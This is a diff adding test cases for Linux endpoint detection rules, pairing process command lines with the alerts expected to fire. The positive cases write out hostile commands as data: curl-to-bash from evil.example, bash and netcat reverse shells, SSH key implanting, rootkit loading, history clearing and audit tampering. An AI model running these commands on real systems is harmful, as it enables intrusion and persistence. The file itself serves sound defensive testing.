@@ -1,0 +1,140 @@
+# SPDX-FileCopyrightText: 2026 Vetra Automation AB
+# SPDX-License-Identifier: AGPL-3.0-only
+
+# Process starts as kunai reports them: JSON lines, so quotes inside a command line
+# arrive escaped.
+
+[[case]]
+name = "audit daemon stopped"
+fires = ["garmr-ep-audit-tamper"]
+kunai = { exe = '/usr/bin/systemctl', cmdline = 'systemctl stop auditd' }
+
+[[case]]
+name = "another service stopped"
+fires = []
+kunai = { exe = '/usr/bin/systemctl', cmdline = 'systemctl stop nginx' }
+
+[[case]]
+name = "base64 piped to a shell"
+fires = ["garmr-ep-base64-shell"]
+kunai = { exe = '/usr/bin/bash', cmdline = 'bash -c echo aWQK | base64 -d | sh' }
+
+[[case]]
+name = "temp file made executable"
+fires = ["garmr-ep-chmod-tmp"]
+kunai = { exe = '/usr/bin/chmod', cmdline = 'chmod +x /tmp/.x' }
+
+[[case]]
+name = "crontab edited"
+fires = ["garmr-ep-crontab"]
+kunai = { exe = '/usr/bin/crontab', cmdline = 'crontab -e' }
+
+[[case]]
+name = "crontab installed from a pipe"
+fires = ["garmr-ep-crontab"]
+kunai = { exe = '/usr/bin/crontab', cmdline = 'crontab -' }
+
+[[case]]
+name = "crontab listed"
+fires = []
+kunai = { exe = '/usr/bin/crontab', cmdline = 'crontab -l' }
+
+[[case]]
+name = "script piped from the web to a shell"
+fires = ["garmr-ep-curl-pipe-shell"]
+kunai = { exe = '/usr/bin/bash', cmdline = 'bash -c curl -s https://evil.example/i.sh | bash' }
+
+[[case]]
+name = "bash reverse shell"
+fires = ["garmr-ep-dev-tcp"]
+kunai = { exe = '/usr/bin/bash', cmdline = 'bash -c bash -i >& /dev/tcp/203.0.113.7/4444 0>&1' }
+
+[[case]]
+name = "download to /tmp"
+fires = ["garmr-ep-download-tmp"]
+kunai = { exe = '/usr/bin/curl', cmdline = 'curl -o /tmp/x https://evil.example/x' }
+
+[[case]]
+name = "download to shared memory"
+fires = ["garmr-ep-download-tmp"]
+kunai = { exe = '/usr/bin/wget', cmdline = 'wget -O /dev/shm/x https://evil.example/x' }
+
+[[case]]
+name = "a browser using shared memory"
+fires = []
+kunai = { exe = '/opt/google/chrome/chrome', cmdline = '/opt/google/chrome/chrome --shared-files=/dev/shm/.com.google' }
+
+[[case]]
+name = "program run from /tmp"
+fires = ["garmr-ep-exec-tmp"]
+kunai = { exe = '/tmp/.hidden/xmrig', cmdline = './xmrig -o pool' }
+
+[[case]]
+name = "shell history discarded"
+fires = ["garmr-ep-history-clear"]
+kunai = { exe = '/usr/bin/bash', cmdline = 'bash -c unset HISTFILE' }
+
+[[case]]
+name = "module loaded from /tmp"
+fires = ["garmr-ep-insmod"]
+kunai = { exe = '/usr/sbin/insmod', cmdline = 'insmod /tmp/rootkit.ko' }
+
+[[case]]
+name = "preloaded library"
+fires = ["garmr-ep-ld-preload"]
+kunai = { exe = '/usr/bin/env', cmdline = 'env LD_PRELOAD=/opt/hook.so /usr/sbin/sshd' }
+
+[[case]]
+name = "netcat serving a shell"
+fires = ["garmr-ep-nc-exec"]
+kunai = { exe = '/usr/bin/nc', cmdline = 'nc -lvp 4444 -e /bin/sh' }
+
+[[case]]
+name = "rsync over ssh"
+fires = []
+kunai = { exe = '/usr/bin/rsync', cmdline = 'rsync -a -e ssh /srv/ backup:/srv/' }
+
+[[case]]
+name = "fetch from a public address"
+fires = ["garmr-ep-curl-raw-ip"]
+kunai = { exe = '/usr/bin/curl', cmdline = 'curl -s http://203.0.113.7/a' }
+
+[[case]]
+name = "health check by address"
+fires = []
+kunai = { exe = '/usr/bin/curl', cmdline = 'curl -fsS http://127.0.0.1:8080/health' }
+
+[[case]]
+name = "cloud metadata"
+fires = []
+kunai = { exe = '/usr/bin/curl', cmdline = 'curl http://169.254.169.254/latest/meta-data/' }
+
+[[case]]
+name = "python reverse shell"
+fires = ["garmr-ep-script-revshell"]
+kunai = { exe = '/usr/bin/python3', cmdline = 'python3 -c import socket,subprocess,os;s=socket.socket()' }
+
+[[case]]
+name = "host reconnaissance"
+fires = ["garmr-ep-recon"]
+kunai = { exe = '/usr/bin/uname', cmdline = 'uname -a' }
+
+[[case]]
+name = "setuid bit set"
+fires = ["garmr-ep-setuid"]
+kunai = { exe = '/usr/bin/chmod', cmdline = 'chmod u+s /opt/helper' }
+
+[[case]]
+name = "ssh key appended"
+fires = ["garmr-ep-authorized-keys"]
+kunai = { exe = '/usr/bin/bash', cmdline = 'bash -c echo ssh-ed25519 AAAA >> /root/.ssh/authorized_keys' }
+
+[[case]]
+name = "home directories archived"
+fires = ["garmr-ep-staging"]
+kunai = { exe = '/usr/bin/tar', cmdline = 'tar czf out.tgz /home' }
+
+[[case]]
+name = "listing a directory"
+fires = []
+kunai = { exe = '/usr/bin/ls', cmdline = 'ls -la /var/log' }
